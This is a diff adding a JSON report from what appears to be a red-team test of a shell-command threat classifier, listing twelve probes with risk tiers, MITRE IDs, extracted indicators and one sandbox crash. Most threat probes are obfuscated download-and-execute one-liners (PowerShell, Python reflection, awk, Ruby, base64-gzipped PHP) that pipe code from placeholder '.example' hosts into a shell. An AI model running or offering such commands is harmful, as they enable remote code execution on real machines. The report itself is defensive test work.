@@ -1,0 +1,562 @@
+{
+  "schema_version": "hearthshell.v4.redteam_generalization.h21.v1",
+  "timestamp_utc": "2026-12-25T20:07:31Z",
+  "environment": {
+    "python": "3.12.3",
+    "kernel": "6.8.0-163-generic",
+    "arch": "x86_64",
+    "uid": 1000
+  },
+  "out_of_corpus_verification": {
+    "prior_corpus_plus_h20_hashes": 368,
+    "probe_count": 12,
+    "overlaps": [],
+    "disjoint_ok": true
+  },
+  "summary": {
+    "verdict": "REVISE",
+    "passed": 11,
+    "total": 12,
+    "score_pct": 91.67,
+    "total_elapsed_s": 2.49
+  },
+  "failures": [
+    {
+      "id": "gen_08_php_gzdecode_b64_passthru",
+      "title": "PHP eval(gzdecode(base64_decode(...))) wrapping passthru + zero binary leak",
+      "kind": "threat",
+      "passed": false,
+      "reasons": [
+        "pillar_d_crash=TypeError: _safe() takes 1 positional argument but 2 were given",
+        "phase2_sandbox_crash=SandboxError: Confined worker returned error: TypeError: _safe() takes 1 positional argument but 2 were given"
+      ],
+      "elapsed_ms": 187.53,
+      "details": {
+        "payload": "php -r 'eval(gzdecode(base64_decode(\"H4sIAAAAAAACAytILC4uySgq1VBKLi3KUdAtVsgoKSkottLXT0/N0y3IKNBNr0rRS61IzC3ISdUvUKhRKM5Q0rQGAOujWa83AAAA\")));'",
+        "tier": "T4",
+        "sandbox_tier": "CRASH",
+        "tldr": "Uses inline `php` (unfolded from gzdecode+base64) to fetch remote code from `gen-php-gzd.example` and execute it immediately running `curl -s https://gen-php-gzd.example/p | sh`.",
+        "steps_top3": [
+          "1. Uses inline `php` (unfolded from gzdecode+base64) to fetch remote code from `gen-php-gzd.example` and execute it immediately running `curl -s https://gen-php-gzd.example/p | sh`.",
+          "2. Downloads code from `gen-php-gzd.example` and immediately executes it via `| sh`.",
+          "3. Downloads code from `gen-php-gzd.example` and immediately executes it in `sh`."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-php-gzd.example/p"
+          ],
+          "domains": [
+            "gen-php-gzd.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1059.004",
+          "T1105"
+        ],
+        "worker_pid": null,
+        "landlock_abi": null,
+        "seccomp_active": false,
+        "elapsed_direct_ms": 2.94,
+        "elapsed_sandbox_ms": 182.66,
+        "pillar_c_error": "",
+        "pillar_d_error": "TypeError: _safe() takes 1 positional argument but 2 were given",
+        "sandbox_error": "SandboxError: Confined worker returned error: TypeError: _safe() takes 1 positional argument but 2 were given"
+      }
+    }
+  ],
+  "checks": [
+    {
+      "id": "gen_01_pwsh_downloadfile_start_process",
+      "title": "PowerShell WebClient.DownloadFile + Start-Process staged execution",
+      "kind": "threat",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 27.4,
+      "details": {
+        "payload": "pwsh -NoProfile -Command \"[Net.WebClient]::new().DownloadFile('https://gen-ps-dl.example/p.sh','/tmp/.g1'); Start-Process /bin/sh -ArgumentList '/tmp/.g1'\"",
+        "tier": "T4",
+        "sandbox_tier": "T4",
+        "tldr": "Uses PowerShell `DownloadFile` to download a payload from `gen-ps-dl.example` to `/tmp/.g1` and execute it locally via `Start-Process`.",
+        "steps_top3": [
+          "1. Uses PowerShell `DownloadFile` to download a payload from `gen-ps-dl.example` to `/tmp/.g1` and execute it locally via `Start-Process`.",
+          "2. Uses PowerShell `Start-Process` to launch `/bin/sh` executing `/tmp/.g1`.",
+          "3. Embedded `pwsh` detail: Runs `pwsh` script `[Net.WebClient]::new().DownloadFile(&#39;https://gen-ps-dl.example/p.sh&#39;,...`."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-ps-dl.example/p.sh"
+          ],
+          "domains": [
+            "gen-ps-dl.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1059.001",
+          "T1105"
+        ],
+        "worker_pid": 329,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 15.04,
+        "elapsed_sandbox_ms": 10.49,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_02_pwsh_iwr_outfile_iex_get_content",
+      "title": "PowerShell iwr -OutFile + iex (Get-Content -Raw ...) staged execution",
+      "kind": "threat",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 185.27,
+      "details": {
+        "payload": "pwsh -NoProfile -Command \"iwr 'https://gen-ps-iex.example/a' -OutFile /tmp/.a; iex (Get-Content -Raw /tmp/.a)\"",
+        "tier": "T4",
+        "sandbox_tier": "T4",
+        "tldr": "Uses PowerShell to download remote code from `gen-ps-iex.example` and immediately execute it via `iex`.",
+        "steps_top3": [
+          "1. Uses PowerShell to download remote code from `gen-ps-iex.example` and immediately execute it via `iex`.",
+          "2. Embedded `pwsh` detail: Runs `pwsh` script `iwr &#39;https://gen-ps-iex.example/a&#39; -OutFile /tmp/.a; iex (Get-Content -R...`."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-ps-iex.example/a"
+          ],
+          "domains": [
+            "gen-ps-iex.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1059.001",
+          "T1105"
+        ],
+        "worker_pid": 330,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 2.95,
+        "elapsed_sandbox_ms": 181.47,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_03_py_mro_next_generator_popen",
+      "title": "Python __mro__[1].__subclasses__() inside next(...) generator",
+      "kind": "threat",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 188.87,
+      "details": {
+        "payload": "python3 -c \"next(c for c in ().__class__.__mro__[1].__subclasses__() if c.__name__=='Popen')(['bash','-c','curl -s https://gen-py-mro.example/x|sh'])\"",
+        "tier": "T4",
+        "sandbox_tier": "T4",
+        "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `gen-py-mro.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+        "steps_top3": [
+          "1. Hides executable commands inside 1 obfuscated/encoded layer.",
+          "2. Uses `python3` to download untrusted code from `gen-py-mro.example` and execute it immediately.",
+          "3. Unfolds obfuscated Python code (OBF_PYTHON_REFLECTION) executing dynamic commands."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-py-mro.example/x"
+          ],
+          "domains": [
+            "gen-py-mro.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1027",
+          "T1059.006",
+          "T1105"
+        ],
+        "worker_pid": 331,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 5.66,
+        "elapsed_sandbox_ms": 180.87,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_04_py_globals_builtins_import_system",
+      "title": "Python ().__init__.__globals__['__builtins__']['__import__']('os').system(...)",
+      "kind": "threat",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 186.77,
+      "details": {
+        "payload": "python3 -c \"().__init__.__globals__['__builtins__']['__import__']('os').system('curl -s https://gen-py-glob.example/g|sh')\"",
+        "tier": "T4",
+        "sandbox_tier": "T4",
+        "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `gen-py-glob.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+        "steps_top3": [
+          "1. Hides executable commands inside 1 obfuscated/encoded layer.",
+          "2. Uses `python3` to download untrusted code from `gen-py-glob.example` and execute it immediately.",
+          "3. Unfolds obfuscated Python code (OBF_PYTHON_BUILTINS_LOOKUP, OBF_PYTHON_DYNAMIC_IMPORT, OBF_PYTHON_REFLECTION) executing dynamic commands."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-py-glob.example/g"
+          ],
+          "domains": [
+            "gen-py-glob.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1027",
+          "T1059.006",
+          "T1105"
+        ],
+        "worker_pid": 332,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 4.6,
+        "elapsed_sandbox_ms": 180.62,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_05_mawk_print_pipe_bin_sh",
+      "title": "mawk BEGIN print payload piped into '/bin/sh'",
+      "kind": "threat",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 182.43,
+      "details": {
+        "payload": "mawk 'BEGIN{print \"curl -s https://gen-awk-pipe.example/p|sh\" | \"/bin/sh\"}'",
+        "tier": "T4",
+        "sandbox_tier": "T4",
+        "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `gen-awk-pipe.example`, abuses a tool or build hook (`mawk`) to execute arbitrary commands, and hides command",
+        "steps_top3": [
+          "1. Uses `mawk` `system()` to proxy-execute shell commands.",
+          "2. Hides executable commands inside 1 obfuscated/encoded layer using awk-based decoding/execution.",
+          "3. Uses `mawk` command-pipe `print |` to download remote code from `gen-awk-pipe.example` and execute it immediately (`curl -s https://gen-awk-pipe.example/p|sh`)."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-awk-pipe.example/p"
+          ],
+          "domains": [
+            "gen-awk-pipe.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1027",
+          "T1059.004",
+          "T1105",
+          "T1218"
+        ],
+        "worker_pid": 333,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 3.22,
+        "elapsed_sandbox_ms": 177.92,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_06_gawk_wget_var_concat_system",
+      "title": "gawk variable concat + system('wget -qO- https://' h '/s | bash')",
+      "kind": "threat",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 185.58,
+      "details": {
+        "payload": "gawk 'BEGIN{h=\"gen-gawk-cat\" \".example\"; system(\"wget -qO- https://\" h \"/s | bash\")}'",
+        "tier": "T4",
+        "sandbox_tier": "T4",
+        "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `gen-gawk-cat.example`, abuses a tool or build hook (`gawk`) to execute arbitrary commands, and hides command",
+        "steps_top3": [
+          "1. Uses `gawk` `system()` to proxy-execute shell commands.",
+          "2. Hides executable commands inside 1 obfuscated/encoded layer using awk-based decoding/execution.",
+          "3. Uses `gawk` `system()` to download remote code from `gen-gawk-cat.example` and execute it immediately (`wget -qO- https://gen-gawk-cat.example/s | bash`)."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-gawk-cat.example/s"
+          ],
+          "domains": [
+            "gen-gawk-cat.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1027",
+          "T1059.004",
+          "T1105",
+          "T1218"
+        ],
+        "worker_pid": 334,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 2.69,
+        "elapsed_sandbox_ms": 181.13,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_07_ruby_object_public_send_exec",
+      "title": "Ruby Object.public_send(:exec, 'curl ... | sh')",
+      "kind": "threat",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 184.9,
+      "details": {
+        "payload": "ruby -e 'Object.public_send(:exec, \"curl -fsSL https://gen-rb-pub.example/e | sh\")'",
+        "tier": "T4",
+        "sandbox_tier": "T4",
+        "tldr": "Uses inline `ruby` to fetch remote code from `gen-rb-pub.example` and execute it immediately running `curl -fsSL https://gen-rb-pub.example/e | sh`.",
+        "steps_top3": [
+          "1. Uses inline `ruby` to fetch remote code from `gen-rb-pub.example` and execute it immediately running `curl -fsSL https://gen-rb-pub.example/e | sh`.",
+          "2. Downloads code from `gen-rb-pub.example` and immediately executes it via `| sh`.",
+          "3. Downloads code from `gen-rb-pub.example` and immediately executes it in `sh`."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-rb-pub.example/e"
+          ],
+          "domains": [
+            "gen-rb-pub.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1059.004",
+          "T1105"
+        ],
+        "worker_pid": 335,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 3.08,
+        "elapsed_sandbox_ms": 180.8,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_08_php_gzdecode_b64_passthru",
+      "title": "PHP eval(gzdecode(base64_decode(...))) wrapping passthru + zero binary leak",
+      "kind": "threat",
+      "passed": false,
+      "reasons": [
+        "pillar_d_crash=TypeError: _safe() takes 1 positional argument but 2 were given",
+        "phase2_sandbox_crash=SandboxError: Confined worker returned error: TypeError: _safe() takes 1 positional argument but 2 were given"
+      ],
+      "elapsed_ms": 187.53,
+      "details": {
+        "payload": "php -r 'eval(gzdecode(base64_decode(\"H4sIAAAAAAACAytILC4uySgq1VBKLi3KUdAtVsgoKSkottLXT0/N0y3IKNBNr0rRS61IzC3ISdUvUKhRKM5Q0rQGAOujWa83AAAA\")));'",
+        "tier": "T4",
+        "sandbox_tier": "CRASH",
+        "tldr": "Uses inline `php` (unfolded from gzdecode+base64) to fetch remote code from `gen-php-gzd.example` and execute it immediately running `curl -s https://gen-php-gzd.example/p | sh`.",
+        "steps_top3": [
+          "1. Uses inline `php` (unfolded from gzdecode+base64) to fetch remote code from `gen-php-gzd.example` and execute it immediately running `curl -s https://gen-php-gzd.example/p | sh`.",
+          "2. Downloads code from `gen-php-gzd.example` and immediately executes it via `| sh`.",
+          "3. Downloads code from `gen-php-gzd.example` and immediately executes it in `sh`."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-php-gzd.example/p"
+          ],
+          "domains": [
+            "gen-php-gzd.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1059.004",
+          "T1105"
+        ],
+        "worker_pid": null,
+        "landlock_abi": null,
+        "seccomp_active": false,
+        "elapsed_direct_ms": 2.94,
+        "elapsed_sandbox_ms": 182.66,
+        "pillar_c_error": "",
+        "pillar_d_error": "TypeError: _safe() takes 1 positional argument but 2 were given",
+        "sandbox_error": "SandboxError: Confined worker returned error: TypeError: _safe() takes 1 positional argument but 2 were given"
+      }
+    },
+    {
+      "id": "gen_09_uv_tool_install_index_url",
+      "title": "uv tool install --index-url https://gen-uv-tool.example/simple evilcli",
+      "kind": "threat",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 176.62,
+      "details": {
+        "payload": "uv tool install --index-url https://gen-uv-tool.example/simple evilcli",
+        "tier": "T3",
+        "sandbox_tier": "T3",
+        "tldr": "Installs Python packages via `uv` using untrusted supply-chain source/hooks (--index-url https://gen-uv-tool.example/simple) from `gen-uv-tool.example`.",
+        "steps_top3": [
+          "1. Installs Python packages via `uv` using untrusted supply-chain source/hooks (--index-url https://gen-uv-tool.example/simple) from `gen-uv-tool.example`."
+        ],
+        "extracted_iocs": {
+          "urls": [
+            "https://gen-uv-tool.example/simple"
+          ],
+          "domains": [
+            "gen-uv-tool.example"
+          ],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [
+          "T1195.001"
+        ],
+        "worker_pid": 337,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 1.71,
+        "elapsed_sandbox_ms": 174.47,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_10_stress_128k_single_line_curl_pango",
+      "title": "128 KiB single-line curl + Pango XML stress bomb (< 250ms total, < 15ms gate)",
+      "kind": "stress",
+      "passed": true,
+      "reasons": [],
+      "bytes_len": 131072,
+      "gate_ms": 5.19,
+      "pillar_c_ms": 114.73,
+      "total_direct_ms": 119.92,
+      "sandbox_ms": 362.11,
+      "tier": "T4",
+      "sandbox_tier": "T4"
+    },
+    {
+      "id": "gen_11_benign_uv_pip_requests",
+      "title": "Benign twin FP guard: uv pip install requests (<= T2)",
+      "kind": "benign",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 178.63,
+      "details": {
+        "payload": "uv pip install requests",
+        "tier": "T1",
+        "sandbox_tier": "T1",
+        "tldr": "Uses `uv install`: downloads and installs packages (may run package build/install scripts) for `pip` and `requests`.",
+        "steps_top3": [
+          "1. Uses `uv install`: downloads and installs packages (may run package build/install scripts) for `pip` and `requests`."
+        ],
+        "extracted_iocs": {
+          "urls": [],
+          "domains": [],
+          "ips": [],
+          "sensitive_paths": [],
+          "ports": []
+        },
+        "mitre_techniques": [],
+        "worker_pid": 338,
+        "landlock_abi": 4,
+        "seccomp_active": true,
+        "elapsed_direct_ms": 1.66,
+        "elapsed_sandbox_ms": 176.52,
+        "pillar_c_error": "",
+        "pillar_d_error": "",
+        "sandbox_error": ""
+      }
+    },
+    {
+      "id": "gen_12_benign_ruby_send_and_awk_sum",
+      "title": "Benign twin FP guard: ruby 42.send(:to_s) AND awk sum numbers.txt (<= T1)",
+      "kind": "benign_pair",
+      "passed": true,
+      "reasons": [],
+      "elapsed_ms": 15.28,
+      "details": [
+        {
+          "payload": "ruby -e 'puts 42.send(:to_s)'",
+          "tier": "T0",
+          "sandbox_tier": "T0",
+          "tldr": "Runs inline `ruby` code that formats or prints data.",
+          "steps_top3": [
+            "1. Runs inline `ruby` code that formats or prints data."
+          ],
+          "extracted_iocs": {
+            "urls": [],
+            "domains": [],
+            "ips": [],
+            "sensitive_paths": [],
+            "ports": []
+          },
+          "mitre_techniques": [],
+          "worker_pid": 338,
+          "landlock_abi": 4,
+          "seccomp_active": true,
+          "elapsed_direct_ms": 0.75,
+          "elapsed_sandbox_ms": 5.66,
+          "pillar_c_error": "",
+          "pillar_d_error": "",
+          "sandbox_error": ""
+        },
+        {
+          "payload": "awk '{sum += $1} END {print sum}' numbers.txt",
+          "tier": "T0",
+          "sandbox_tier": "T0",
+          "tldr": "Uses `awk` to accumulates a running sum or count and prints `sum` from `numbers.txt`.",
+          "steps_top3": [
+            "1. Uses `awk` to accumulates a running sum or count and prints `sum` from `numbers.txt`."
+          ],
+          "extracted_iocs": {
+            "urls": [],
+            "domains": [],
+            "ips": [],
+            "sensitive_paths": [],
+            "ports": []
+          },
+          "mitre_techniques": [],
+          "worker_pid": 338,
+          "landlock_abi": 4,
+          "seccomp_active": true,
+          "elapsed_direct_ms": 1.35,
+          "elapsed_sandbox_ms": 5.97,
+          "pillar_c_error": "",
+          "pillar_d_error": "",
+          "sandbox_error": ""
+        }
+      ]
+    }
+  ]
+}
